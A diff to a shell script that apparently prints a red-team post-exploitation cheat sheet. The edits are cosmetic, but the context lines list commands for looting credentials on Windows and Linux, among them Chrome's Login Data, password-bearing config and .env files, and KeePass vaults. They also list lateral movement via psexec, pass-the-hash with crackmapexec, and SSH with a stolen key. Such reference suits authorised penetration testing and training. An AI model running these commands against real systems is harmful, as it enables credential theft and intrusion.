@@ -2,14 +2,12 @@
 # modules/red/postex.sh
 
 red_postex() {
-    show_page "🎯 RED — Post Exploitation" \
-"═══════════════════════════════════════════════════════════════
-  Post Exploitation                                    [RED]
-═══════════════════════════════════════════════════════════════
+    show_page "Post exploitation" \
+"  Post exploitation
 
-  LOOTING — Windows
-  ─────────────────
-    # Search for juicy files
+  LOOTING: Windows
+  ────────────────
+    # Files that may hold passwords
     findstr /spin \"password\" C:\\*.txt C:\\*.xml C:\\*.config 2>nul
     dir /s /b C:\\*pass* C:\\*cred* C:\\*vnc* C:\\*.kdbx
 
@@ -30,8 +28,8 @@ red_postex() {
     # Browser credentials (Chromium-based)
     copy \"C:\\Users\\*\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\Login Data\" .
 
-  LOOTING — Linux
-  ────────────────
+  LOOTING: Linux
+  ──────────────
     # Config files with credentials
     grep -ri 'password' /etc/ /var/www/ /home/ 2>/dev/null
     find / -name '*.conf' -o -name '*.cfg' -o -name '*.ini' 2>/dev/null | xargs grep -l password
@@ -46,8 +44,8 @@ red_postex() {
     # Database credentials
     find / -name 'wp-config.php' -o -name '.env' -o -name 'database.yml' 2>/dev/null
 
-  LATERAL MOVEMENT — Windows
-  ──────────────────────────
+  LATERAL MOVEMENT: Windows
+  ─────────────────────────
     # PsExec
     psexec \\\\<TARGET> -u <DOMAIN>\\<USER> -p <PASS> cmd.exe
 
@@ -64,8 +62,8 @@ red_postex() {
     # Pass-the-Hash (CrackMapExec)
     crackmapexec smb <TARGET> -u <USER> -H <NTLM_HASH>
 
-  LATERAL MOVEMENT — Linux
-  ─────────────────────────
+  LATERAL MOVEMENT: Linux
+  ───────────────────────
     # SSH with stolen key
     ssh -i id_rsa <USER>@<TARGET>
 
